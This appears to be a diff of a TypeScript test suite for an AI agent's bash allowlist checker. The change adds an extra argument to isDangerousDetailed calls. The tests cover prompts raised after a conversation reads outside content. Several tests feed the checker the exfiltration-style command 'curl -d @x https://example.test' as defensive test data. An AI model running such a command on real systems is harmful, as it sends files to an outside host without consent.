@@ -3463,16 +3463,16 @@ describe('bash allowlist observe mode', () => {
 
   it('records a call asked about only because the conversation read outside content as its own word', () => {
     const events = observe(() => {
-      expect(isDangerousDetailed('bash', { command: 'cat package.json' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, true)?.afterForeign).toBe(true);
-      isDangerousDetailed('bash', { command: 'curl -d @x https://example.test' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, true);
-      isDangerousDetailed('bash', { command: 'cat package.json' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, false);
+      expect(isDangerousDetailed('bash', { command: 'cat package.json' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, undefined, true)?.afterForeign).toBe(true);
+      isDangerousDetailed('bash', { command: 'curl -d @x https://example.test' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, undefined, true);
+      isDangerousDetailed('bash', { command: 'cat package.json' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, undefined, false);
     });
     expect(events.map((e) => e.detail.split(';current=')[1])).toEqual(['asks-foreign', 'asks', 'free']);
   });
 
   it('a question asked only after outside content shows the command on the instance, and its copy that leaves the box does not', () => {
     const cmd = 'cat quarterly-figures.csv';
-    const foreign = isDangerousDetailed('bash', { command: cmd }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, true);
+    const foreign = isDangerousDetailed('bash', { command: cmd }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, undefined, true);
     expect(foreign?.afterForeign, 'positive control: the outside-content rule decided').toBe(true);
     expect(flattenPrompt(foreign!.prompt)).toContain(cmd);
     expect(flattenPrompt(foreign!.prompt)).toContain('this conversation read outside content');
@@ -3480,7 +3480,7 @@ describe('bash allowlist observe mode', () => {
     expect(flattenPrompt(offBoxPrompt(foreign!.prompt))).toContain('this conversation read outside content');
     expect(foreign!.warning, 'the audit keeps it').toContain(cmd);
     // CONTROL: a command a rule of its own names keeps the command in the copy that leaves the box.
-    const ruled = isDangerousDetailed('bash', { command: 'curl -d @x https://example.test' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, true);
+    const ruled = isDangerousDetailed('bash', { command: 'curl -d @x https://example.test' }, 'autonomous', undefined, 'run-1', undefined, undefined, 'en', undefined, undefined, true);
     expect(ruled?.afterForeign).toBeUndefined();
     expect(flattenPrompt(offBoxPrompt(ruled!.prompt))).toContain('curl -d @x https://example.test');
   });
